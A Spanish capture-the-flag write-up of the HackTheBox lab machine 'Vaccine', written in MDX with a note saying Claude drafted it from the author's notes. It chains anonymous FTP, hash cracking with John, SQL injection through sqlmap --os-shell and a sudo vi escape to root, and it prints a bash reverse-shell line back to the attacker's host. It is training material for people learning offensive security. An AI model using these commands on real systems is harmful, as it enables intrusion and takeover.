@@ -1,0 +1,448 @@
+---
+titulo: "Vaccine"
+plataforma: HackTheBox
+dificultad: Muy fácil
+so: Linux
+fecha: 2026-12-16
+tecnicas:
+  - Escaneo de puertos
+  - FTP
+  - Acceso anónimo
+  - Crackeo de hashes
+  - Contraseñas débiles
+  - Inyección SQL
+  - PostgreSQL
+  - Shell inversa
+  - SSH
+resumen: "Máquina Linux con un FTP anónimo que guarda una copia cifrada del login de la web. Tras crackear el zip y el hash MD5 del administrador, una inyección SQL en el buscador da ejecución de comandos como postgres, y una regla de sudo sobre vi lleva a root."
+serie:
+  nombre: Starting Point
+  tier: 2
+borrador: false
+---
+
+Máquina del Tier 2 de Starting Point. Las preguntas guiadas (tasks) de HackTheBox aparecen plegadas en la
+sección donde se responden: intenta contestarlas antes de abrirlas.
+
+<Ruta
+  titulo="Camino seguido en Vaccine, de la conexión a la flag de root"
+  pasos={[
+    { titulo: 'nmap -sCV', detalle: 'FTP anónimo con backup.zip, SSH y una web con login' },
+    { titulo: 'zip2john + john', detalle: 'Contraseña del zip y hash MD5 del admin de la web' },
+    { titulo: 'sqlmap --os-shell', detalle: 'Inyección SQL en PostgreSQL: comandos como postgres' },
+    { titulo: 'Shell inversa + SSH', detalle: 'Contraseña de postgres en el código de la web' },
+    { titulo: 'sudo vi → :shell', detalle: 'vi se ejecuta como root y abre una shell de root', meta: true },
+  ]}
+/>
+
+> La IP `10.129.14.3` es la que tenía la máquina en mi sesión; a ti te saldrá otra. También uso mi IP de
+> VPN `10.10.14.115`: la tuya será distinta.
+
+## Reconocimiento
+
+Busco los puertos abiertos, qué servicio y versión hay detrás de cada uno, y paso los scripts por defecto de
+nmap:
+
+<Cmd c="nmap -sCV 10.129.14.3" notas={{ "10.129.14.3": "IP de la máquina objetivo." }} />
+
+```text
+Not shown: 997 closed tcp ports (conn-refused)
+PORT   STATE SERVICE VERSION
+21/tcp open  ftp     vsftpd 3.0.3
+| ftp-anon: Anonymous FTP login allowed (FTP code 230)
+|_-rwxr-xr-x    1 0        0            2533 Apr 13  2021 backup.zip
+22/tcp open  ssh     OpenSSH 8.0p1 Ubuntu 6ubuntu0.1 (Ubuntu Linux; protocol 2.0)
+80/tcp open  http    Apache httpd 2.4.41 ((Ubuntu))
+| http-cookie-flags:
+|   /:
+|     PHPSESSID:
+|_      httponly flag not set
+|_http-title: MegaCorp Login
+Service Info: OSs: Unix, Linux; CPE: cpe:/o:linux:linux_kernel
+```
+
+Hay tres puertos abiertos: **FTP** (21), **SSH** (22) y **HTTP** (80). Los scripts por defecto ya dan dos
+pistas importantes: el script `ftp-anon` ha entrado al FTP sin credenciales y ha visto un fichero
+`backup.zip`, y la web del puerto 80 es un formulario de inicio de sesión («MegaCorp Login») hecho en PHP
+(la cookie `PHPSESSID`).
+
+<Pista titulo="Tarea 1 · Además de SSH y HTTP, ¿qué otro servicio hay en esta máquina?">
+  **FTP**.
+</Pista>
+
+## Enumeración
+
+### FTP anónimo
+
+Me conecto al FTP con el usuario `anonymous`. El servidor pide contraseña, pero con ese usuario acepta
+cualquiera, así que basta con pulsar Enter:
+
+<Cmd c="ftp 10.129.14.3" notas={{ "10.129.14.3": "IP de la máquina objetivo." }} />
+
+Dentro, `ls` lista el contenido, `get` descarga el fichero a mi directorio actual y `bye` cierra la sesión:
+
+```text
+220 (vsFTPd 3.0.3)
+Name (10.129.14.3:root): anonymous
+331 Please specify the password.
+Password:
+230 Login successful.
+ftp> ls
+-rwxr-xr-x    1 0        0            2533 Apr 13  2021 backup.zip
+ftp> get backup.zip
+226 Transfer complete.
+2533 bytes received in 00:00 (104.07 KiB/s)
+ftp> bye
+221 Goodbye.
+```
+
+<Pista titulo="Tarea 2 · Este servicio se puede configurar para permitir el acceso con cualquier contraseña para un usuario concreto. ¿Cuál es ese usuario?">
+  **anonymous**.
+</Pista>
+
+<Pista titulo="Tarea 3 · ¿Cómo se llama el fichero descargado a través de este servicio?">
+  **backup.zip**.
+</Pista>
+
+### Un zip con contraseña
+
+Al intentar descomprimirlo, pide una contraseña para `index.php`:
+
+<Cmd c="unzip backup.zip" notas={{ "backup.zip": "Fichero descargado del FTP." }} />
+
+```text
+Archive:  backup.zip
+[backup.zip] index.php password:
+```
+
+Ese `index.php` probablemente es el código del login de la web, así que merece la pena abrirlo. John the
+Ripper no ataca el zip directamente: primero hay que convertirlo en una línea de hash que entienda, y para
+eso John trae la utilidad `zip2john`. Guardo su salida en un fichero `hash`:
+
+<Cmd
+  c="zip2john backup.zip > hash"
+  notas={{ "backup.zip": "Zip cifrado.", "hash": "Fichero donde se guarda la línea de hash para John." }}
+/>
+
+```text
+ver 2.0 efh 5455 efh 7875 backup.zip/index.php PKZIP Encr: TS_chk, cmplen=1201, decmplen=2594, crc=3A41AE06 ts=5722 cs=5722 type=8
+ver 2.0 efh 5455 efh 7875 backup.zip/style.css PKZIP Encr: TS_chk, cmplen=986, decmplen=3274, crc=1B1CCD6A ts=989A cs=989a type=8
+NOTE: It is assumed that all files in each archive have the same password.
+```
+
+El zip contiene `index.php` y `style.css`. La línea que queda en `hash` (`backup.zip:$pkzip$...`) no es la
+contraseña cifrada: son datos del zip con los que John puede comprobar si cada candidata lo abre.
+
+<Pista titulo="Tarea 4 · ¿Qué script viene con John The Ripper y genera, a partir de un zip protegido con contraseña, un hash en un formato que permite intentar crackearlo?">
+  **zip2john**.
+</Pista>
+
+### Crackear el zip
+
+Como diccionario uso `rockyou.txt`. En Pwnbox venía comprimido en `/usr/share/wordlists/`, y como ese
+directorio es de root, hay que descomprimirlo con `sudo`:
+
+<Cmd c="sudo gunzip rockyou.txt.gz" notas={{ "rockyou.txt.gz": "Diccionario comprimido, en /usr/share/wordlists/." }} />
+
+Con el diccionario listo, John prueba sus palabras contra el hash:
+
+<Cmd
+  c="john --wordlist=/usr/share/wordlists/rockyou.txt hash"
+  notas={{ "/usr/share/wordlists/rockyou.txt": "Diccionario rockyou.", "hash": "Fichero generado con zip2john." }}
+/>
+
+```text
+Loaded 1 password hash (PKZIP [32/64])
+741852963        (backup.zip)
+1g 0:00:00:00 DONE (2026-12-16 11:57) 50.00g/s 409600p/s 409600c/s 409600C/s 123456..whitetiger
+```
+
+La contraseña del zip es **741852963**, una secuencia del teclado numérico que está en rockyou y cae en menos
+de un segundo.
+
+### El código del login
+
+Descomprimo el zip con esa contraseña (`unzip backup.zip` otra vez) y leo el `index.php`:
+
+<Cmd c="cat index.php" notas={{ "index.php": "Código del login extraído del zip." }} />
+
+El bloque PHP del principio es el que comprueba el login:
+
+```php
+<?php
+session_start();
+  if(isset($_POST['username']) && isset($_POST['password'])) {
+    if($_POST['username'] === 'admin' && md5($_POST['password']) === "2cb42f8734ea607eefed3b70af13bbd3") {
+      $_SESSION['login'] = "true";
+      header("Location: dashboard.php");
+    }
+  }
+?>
+```
+
+El usuario tiene que ser `admin`, y a la contraseña que se escribe se le aplica `md5()` y se compara con
+`2cb42f8734ea607eefed3b70af13bbd3`. La web no guarda la contraseña, sino su **hash MD5**. Un hash no se
+descifra, pero MD5 es muy rápido y aquí no lleva sal, así que se puede atacar igual que el zip: calcular el
+MD5 de cada palabra del diccionario y ver cuál coincide.
+
+### Crackear el hash MD5
+
+Guardo el hash, solo, en un fichero `md5hash`. Esta vez hay que indicarle a John el formato, porque 32
+caracteres hexadecimales pueden ser varios tipos de hash. Busco el nombre en su lista de formatos:
+
+<Cmd c="john --list=formats | grep -i md5" notas={{ "md5": "Texto que se busca en la lista de formatos." }} />
+
+Entre los resultados está **`Raw-MD5`**, que es el MD5 «crudo», tal cual lo devuelve la función `md5()` de
+PHP (no confundir con `md5crypt`, el formato `$1$sal$...` de las contraseñas antiguas de Linux).
+
+<Cmd
+  c="john --wordlist=/usr/share/wordlists/rockyou.txt --format=raw-md5 md5hash"
+  notas={{
+    "/usr/share/wordlists/rockyou.txt": "Diccionario rockyou.",
+    "raw-md5": "MD5 sin sal ni prefijo.",
+    "md5hash": "Fichero con el hash de index.php.",
+  }}
+/>
+
+```text
+Loaded 1 password hash (Raw-MD5 [MD5 256/256 AVX2 8x3])
+qwerty789        (?)
+1g 0:00:00:00 DONE (2026-12-16 12:04) 100.0g/s 10022Kp/s 10022Kc/s 10022KC/s shunda..pogimo
+```
+
+Las credenciales de la web son **admin / qwerty789**.
+
+<Pista titulo="Tarea 5 · ¿Cuál es la contraseña del usuario admin de la web?">
+  **qwerty789**.
+</Pista>
+
+## Acceso inicial
+
+### El buscador del catálogo
+
+Con `admin` / `qwerty789` entro en `http://10.129.14.3` y llego a `dashboard.php`: un «MegaCorp Car
+Catalogue», una tabla de coches con un buscador. Al buscar, el texto viaja en la URL:
+`dashboard.php?search=sed`. Si busco solo una comilla simple (`'`), la página muestra un error:
+
+```text
+ERROR: unterminated quoted string at or near "'" LINE 1: Select * from cars where name ilike '%'%'
+```
+
+El error enseña la consulta entera: lo que escribo se pega tal cual dentro de
+`Select * from cars where name ilike '%…%'`, y mi comilla cierra la cadena antes de tiempo. Eso es una
+**inyección SQL**. Además, `ilike` y el formato del mensaje son de **PostgreSQL**.
+
+### sqlmap
+
+El buscador solo se ve con la sesión iniciada, así que a `sqlmap` le paso mi cookie de sesión (la copio del
+navegador: F12, Almacenamiento, Cookies). Primero solo detecto:
+
+<Cmd
+  c={`sqlmap -u "http://10.129.14.3/dashboard.php?search=test" --cookie="PHPSESSID=br7ptg6cfrded350occunrr1l0"`}
+  notas={{
+    "http://10.129.14.3/dashboard.php?search=test": "Página del buscador; search es el parámetro que se prueba.",
+    "PHPSESSID=br7ptg6cfrded350occunrr1l0": "Mi cookie de sesión como admin. La tuya será otra.",
+  }}
+/>
+
+```text
+[INFO] heuristic (basic) test shows that GET parameter 'search' might be injectable (possible DBMS: 'PostgreSQL')
+---
+Parameter: search (GET)
+    Type: boolean-based blind
+    Title: PostgreSQL AND boolean-based blind - WHERE or HAVING clause (CAST)
+
+    Type: error-based
+    Title: PostgreSQL AND error-based - WHERE or HAVING clause
+
+    Type: stacked queries
+    Title: PostgreSQL > 8.1 stacked queries (comment)
+    Payload: search=test';SELECT PG_SLEEP(5)--
+
+    Type: time-based blind
+    Title: PostgreSQL > 8.1 AND time-based blind
+---
+web server operating system: Linux Ubuntu 20.10 or 20.04 or 19.10 (eoan or focal)
+web application technology: Apache 2.4.41
+back-end DBMS: PostgreSQL
+```
+
+El parámetro `search` es inyectable de cuatro formas y el motor es PostgreSQL. La que más importa es
+**stacked queries**: con `;` se cierra la consulta original y se puede lanzar otra consulta completa. Repito
+el comando añadiendo `--os-shell` para intentar ejecutar comandos en el sistema:
+
+<Cmd
+  c={`sqlmap -u "http://10.129.14.3/dashboard.php?search=test" --cookie="PHPSESSID=br7ptg6cfrded350occunrr1l0" --os-shell`}
+  notas={{
+    "http://10.129.14.3/dashboard.php?search=test": "Página del buscador; search es el parámetro inyectable.",
+    "PHPSESSID=br7ptg6cfrded350occunrr1l0": "Mi cookie de sesión como admin. La tuya será otra.",
+  }}
+/>
+
+```text
+[INFO] testing if current user is DBA
+[INFO] retrieved: '1'
+[INFO] going to use 'COPY ... FROM PROGRAM ...' command execution
+[INFO] calling Linux OS shell. To quit type 'x' or 'q' and press ENTER
+os-shell> whoami
+command standard output: 'postgres'
+os-shell> id
+command standard output: 'uid=111(postgres) gid=117(postgres) groups=117(postgres),116(ssl-cert)'
+```
+
+El usuario con el que la web se conecta a la base de datos es administrador (**DBA**), y eso permite a
+sqlmap usar `COPY ... FROM PROGRAM`, que ejecuta un programa del sistema desde SQL. Ya ejecuto comandos como
+**postgres**.
+
+<Pista titulo="Tarea 6 · ¿Qué opción se le puede pasar a sqlmap para intentar ejecutar comandos a través de la inyección SQL?">
+  **--os-shell**.
+</Pista>
+
+### Una shell de verdad
+
+La `os-shell` es lenta (cada comando es una petición HTTP) y no es interactiva, así que la uso para lanzar
+una shell inversa. En otra terminal dejo netcat escuchando:
+
+<Cmd c="sudo nc -lvnp 444" notas={{ "444": "Puerto en el que escucho la conexión de vuelta." }} />
+
+Hace falta `sudo` porque el 444 es un puerto por debajo de 1024, y en Linux solo root puede escuchar en
+ellos. Después, en `os-shell>`, envío la shell inversa de bash. La os-shell no ejecuta los comandos con
+bash, y `/dev/tcp/...` es una función que solo entiende bash, así que la envuelvo en `bash -c`:
+
+```text
+os-shell> bash -c "bash -i >& /dev/tcp/10.10.14.115/444 0>&1"
+```
+
+Netcat recibe la conexión:
+
+```text
+Listening on 0.0.0.0 444
+Connection received on 10.129.14.3 33758
+bash: cannot set terminal process group (2165): Inappropriate ioctl for device
+bash: no job control in this shell
+postgres@vaccine:/var/lib/postgresql/11/main$
+```
+
+### La flag de usuario
+
+`$HOME` sale vacío en esta shell (la lanzó el servicio de PostgreSQL, no un inicio de sesión), así que busco
+el directorio personal de postgres en `/etc/passwd`:
+
+<Cmd c="grep postgres /etc/passwd" notas={{ "postgres": "Usuario que se busca." }} />
+
+```text
+postgres:x:111:117:PostgreSQL administrator,,,:/var/lib/postgresql:/bin/bash
+```
+
+El sexto campo es el directorio personal: `/var/lib/postgresql`. Allí está `user.txt`. La flag no se
+publica: la tienes que conseguir tú.
+
+<Pista titulo="Flag de usuario · Envía la flag que está en el directorio personal del usuario postgres">
+  Está en `/var/lib/postgresql/user.txt`.
+</Pista>
+
+## Escalada de privilegios
+
+### La contraseña de postgres
+
+Para ver qué puede ejecutar postgres como root hace falta `sudo -l`, que pide su contraseña. La web se
+conecta sola a PostgreSQL, así que esas credenciales tienen que estar en su código. Los ficheros de la web
+están en `/var/www/html`, y el que hace las búsquedas es `dashboard.php`. Busco la llamada de conexión, que
+en PHP es `pg_connect`:
+
+<Cmd
+  c="grep pg_ /var/www/html/dashboard.php"
+  notas={{ "pg_": "Prefijo de las funciones de PostgreSQL en PHP.", "/var/www/html/dashboard.php": "Página del buscador." }}
+/>
+
+```text
+	  $conn = pg_connect("host=localhost port=5432 dbname=carsdb user=postgres password=P@s5w0rd!");
+	  $result = pg_query($conn,$q);
+			    die(pg_last_error($conn));
+	  while($row = pg_fetch_array($result, NULL, PGSQL_NUM))
+```
+
+La contraseña de postgres es **P@s5w0rd!**, en texto plano. Y la línea `die(pg_last_error($conn))` es la que
+mostraba en la web el error SQL completo.
+
+### SSH como postgres
+
+La shell inversa se cortó sola al poco rato. Con la contraseña ya puedo entrar por SSH, que es estable:
+
+<Cmd c="ssh postgres@10.129.14.3" notas={{ "postgres@10.129.14.3": "Usuario postgres en la IP de la máquina objetivo." }} />
+
+```text
+Are you sure you want to continue connecting (yes/no/[fingerprint])? yes
+Warning: Permanently added '10.129.14.3' (ED25519) to the list of known hosts.
+postgres@10.129.14.3's password:
+Welcome to Ubuntu 19.10 (GNU/Linux 5.3.0-64-generic x86_64)
+postgres@vaccine:~$
+```
+
+### sudo -l
+
+<Cmd c="sudo -l" />
+
+```text
+User postgres may run the following commands on vaccine:
+    (ALL) /bin/vi /etc/postgresql/11/main/pg_hba.conf
+```
+
+postgres puede ejecutar como root el editor `vi`, pero solo con ese fichero de configuración de PostgreSQL.
+
+<Pista titulo="Tarea 7 · ¿Qué programa puede ejecutar el usuario postgres como root con sudo?">
+  **vi**.
+</Pista>
+
+### Escapar de vi
+
+La regla limita el fichero, pero no lo que vi puede hacer: desde su línea de órdenes se pueden ejecutar
+programas del sistema, y si vi corre como root, esos programas también. GTFOBins (la web que recopila cómo
+abusar de programas legítimos) lo recoge en la ficha de `vi`. Lanzo vi exactamente como lo permite la regla:
+
+<Cmd
+  c="sudo /bin/vi /etc/postgresql/11/main/pg_hba.conf"
+  notas={{ "/etc/postgresql/11/main/pg_hba.conf": "El único fichero que la regla de sudo permite abrir." }}
+/>
+
+Con el fichero abierto, escribo la orden de vi `:shell` y pulso Enter. Vi abre una shell, y como vi es root,
+la shell también:
+
+```text
+root@vaccine:/var/lib/postgresql#
+```
+
+(Desde esa shell repetí la prueba con la otra variante de GTFOBins, `:!/bin/sh`, y `whoami` también
+devolvía `root`.)
+
+### La flag de root
+
+Está en el directorio personal de root, `/root`:
+
+```text
+# cd /root
+# ls
+pg_hba.conf  root.txt  snap
+```
+
+<Pista titulo="Flag de root · Envía la flag que está en el directorio personal de root">
+  Está en `/root/root.txt`.
+</Pista>
+
+## Lecciones aprendidas
+
+- **Qué fallé:** varios tropiezos de terminal. Lancé `john` desde `/usr/share/wordlists` con la ruta
+  relativa `hash`, que estaba en mi home (`No such file or directory`). Con el MD5 olvidé `--wordlist` y
+  John pasó de sus modos rápidos a la fuerza bruta (`incremental`), que no termina. Pegué literalmente los
+  huecos `<IP>` de una plantilla de sqlmap. `nc -lvnp 444` falló por usar un puerto privilegiado sin `sudo`.
+  Y en SSH pulsé Enter sin escribir `yes` en la pregunta de la huella, lo que corta la conexión.
+- **Lo que enseña la máquina:** los fallos se encadenan. Un FTP anónimo con una copia del código, una
+  contraseña del zip y otra de la web que están en rockyou, un hash MD5 sin sal, una consulta SQL que pega la
+  entrada del usuario y además enseña los errores, una base de datos conectada con un superusuario, una
+  contraseña en texto plano en el código y una regla de sudo sobre un editor. Arreglar cualquiera de ellos
+  habría cortado el camino.
+- **Qué haré la próxima vez:** usar rutas absolutas o comprobar con `pwd` dónde estoy, revisar que el
+  comando de John lleva `--wordlist`, escuchar en puertos altos (4444, 9001…) para no necesitar `sudo`, y en
+  cuanto consiga una contraseña, pasar a SSH en vez de depender de una shell inversa que se corta.
+
+{/* Redactado por Claude a partir de tus apuntes; revisa sobre todo las frases de "Lecciones aprendidas". */}
